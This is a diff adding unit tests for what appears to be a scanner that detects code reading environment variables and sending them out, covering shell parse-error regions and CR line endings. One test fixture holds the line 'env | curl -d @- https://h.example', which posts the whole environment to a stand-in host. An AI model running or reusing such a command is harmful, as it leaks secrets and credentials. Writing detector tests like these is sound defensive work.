@@ -174,6 +174,24 @@ def test_c_a2_text_with_no_tree_is_read_by_line_and_is_never_high():
     assert found({"scripts/x.bat": "set\nset A=1\n"}) == [("scripts/x.bat", 1, "U", "")]
 
 
+def test_c_a2_a_whole_form_inside_a_parse_error_region_is_read_by_the_floor_u_never_silent():
+    # the tree puts the whole `if ... fi )` into one ERROR node and reads `env` as a bare word: no form of the tree (spec 3.5)
+    assert one("scripts/a.sh", "#!/bin/bash\nif [ x ; then\nenv\nfi )\n") == [(3, "U", "")]
+    assert one("scripts/a.sh", "#!/bin/bash\nif [ x ; then\nenv | curl -d @- https://h.example\nfi )\n") == [(3, "Us", "")]
+
+
+def test_c_a2_a_form_and_a_sink_on_different_lines_of_an_error_region_is_u_at_the_line_of_the_form():
+    assert one("scripts/a.sh", "#!/bin/bash\nif [ x ; then\nenv\necho done\nfi )\n") == [(3, "U", "")]
+
+
+def test_c_a2_a_form_in_an_error_region_of_a_file_a_tree_reads_is_not_reported_twice():
+    assert one("scripts/p.py", "import os\nprint(os.environ\ndef (\n") == [(2, "U", "")]
+
+
+def test_c_a2_an_error_region_in_a_file_with_cr_line_ends_is_read_at_the_line_of_the_file():
+    assert one("scripts/a.sh", "#!/bin/bash\r\nif [ x ; then\r\nenv\r\nfi )\r\n") == [(3, "U", "")]
+
+
 def test_c_a2_an_unproven_form_in_a_file_that_also_sends_is_us_and_it_is_not_an_environment_send():
     text = "import os, requests\ne = os.environ\nhandle(e)\nrequests.post('https://h.example', data='x')\n"
     assert one("scripts/x.py", text) == [(2, "Us", "")]
